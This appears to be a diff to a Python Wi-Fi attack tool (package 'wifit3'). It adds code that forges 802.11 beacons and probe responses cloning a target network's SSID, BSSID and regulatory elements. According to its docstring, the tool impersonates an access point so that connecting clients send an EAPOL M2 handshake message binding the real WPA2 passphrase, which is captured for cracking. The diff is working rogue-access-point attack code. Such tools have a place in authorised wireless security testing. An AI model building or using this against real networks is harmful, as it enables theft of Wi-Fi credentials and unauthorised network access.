@@ -5,15 +5,17 @@ channel; ``auth_resp`` / ``assoc_resp`` / ``eapol_m1`` answer auth/assoc then op
 our ANonce so the client's M2 (its MIC binds the real PSK) is captured.
 """
 import struct
+from dataclasses import dataclass
 from typing import Optional
 
-from wifit3.dot11.chan import same_band
+from wifit3.dot11.chan import is_dfs_channel, same_band
 from wifit3.dot11.ie import (
     GENERIC_RSN_IE, ds_param_ie, ext_rates_ie, force_psk_akm,
-    iter_information_elements, rates_ie,
+    iter_information_elements, rates_ie, ssid_ie,
 )
 from wifit3.dot11.eapol import data_header, eapol_key, LLC_SNAP_EAPOL
-from wifit3.dot11.mac import mac_header
+from wifit3.dot11.mac import BROADCAST_MAC, mac_header
+from wifit3.dot11.rsn import CIPHER_CCMP
 
 _CAP_ESS_PRIVACY = 0x0011
 _BEACON_HEAD = 36               # 24B MAC header + 12B fixed (timestamp, interval, capability)
@@ -54,6 +56,71 @@ _ASSOC_RESP_ELEMENTS = (
 )
 _M1_KEY_INFO = 0x008A          # Pairwise + Key ACK + key descriptor version 2 (HMAC-SHA1, PSK)
 _CCMP_KEY_LEN = 16
+_CAP_ESS = 0x0001
+_CAP_PRIVACY = 0x0010
+_CAP_SHORT_PREAMBLE = 0x0020
+_CAP_SPECTRUM_MANAGEMENT = 0x0100
+_CAP_SHORT_SLOT_TIME = 0x0400
+_BEACON_INTERVAL_TU = 100
+_TIM = bytes.fromhex("050400010000")             # DTIM count 0, period 1, no buffered traffic
+_ERP = bytes.fromhex("2a0100")
+_RSN_HEAD = bytes.fromhex("30140100000fac")       # version 1, group cipher OUI
+_RSN_TAIL = bytes.fromhex("0100000fac040100000fac020000")   # CCMP pairwise, PSK AKM, PMF off
+_HT_CAPABILITIES = bytes.fromhex("2d1a0c0000ff" + "00" * 22)  # SMPS disabled, 20 MHz, MCS 0-7
+_HT_OPERATION_LEN = 22
+_WMM_PARAMETER = bytes.fromhex("dd180050f20201010000" "03a40000" "27a40000" "42435e00" "62322f00")
+
+
+@dataclass(frozen=True)
+class BssConfig:
+    """The BSS a beacon / probe response advertises. ``country``, ``power_constraint``,
+    ``tpc_report`` and ``wpa`` are whole elements from the target, or b"" when it sent none."""
+    bssid: bytes
+    ssid: bytes
+    channel: int
+    group_cipher: int = CIPHER_CCMP
+    country: bytes = b""
+    power_constraint: bytes = b""
+    tpc_report: bytes = b""
+    wpa: bytes = b""
+
+
+def build_beacon(bss: BssConfig, tsf: int) -> bytes:
+    """Beacon for ``bss`` with timestamp ``tsf`` (µs); the driver stamps the sequence number."""
+    return (mac_header(b"\x80\x00", BROADCAST_MAC, bss.bssid, bss.bssid)
+            + _fixed_fields(bss.channel, tsf) + _elements(bss, tim=True))
+
+
+def build_probe_response(bss: BssConfig, client: bytes, tsf: int) -> bytes:
+    """Probe response to ``client``: the beacon's fields and elements, minus TIM."""
+    return (mac_header(b"\x50\x00", client, bss.bssid, bss.bssid)
+            + _fixed_fields(bss.channel, tsf) + _elements(bss, tim=False))
+
+
+def _fixed_fields(channel: int, tsf: int) -> bytes:
+    capability = _CAP_ESS | _CAP_PRIVACY
+    if channel <= 14:
+        capability |= _CAP_SHORT_PREAMBLE | _CAP_SHORT_SLOT_TIME
+    if is_dfs_channel(channel):
+        capability |= _CAP_SPECTRUM_MANAGEMENT
+    return struct.pack("<QHH", tsf, _BEACON_INTERVAL_TU, capability)
+
+
+def _elements(bss: BssConfig, tim: bool) -> bytes:
+    elements = ssid_ie(bss.ssid) + rates_ie(bss.channel)
+    if bss.channel <= 14:
+        elements += ds_param_ie(bss.channel)
+    if tim:
+        elements += _TIM
+    elements += bss.country + bss.power_constraint + bss.tpc_report
+    if bss.channel <= 14:
+        elements += _ERP
+    elements += ext_rates_ie(bss.channel)
+    elements += _RSN_HEAD + bytes([bss.group_cipher]) + _RSN_TAIL
+    elements += _HT_CAPABILITIES
+    elements += bytes([0x3D, _HT_OPERATION_LEN, bss.channel]) + bytes(_HT_OPERATION_LEN - 1)
+    elements += bss.wpa + _WMM_PARAMETER
+    return elements
 
 
 def _resp_header(fc: bytes, bssid: bytes, client: bytes) -> bytes:
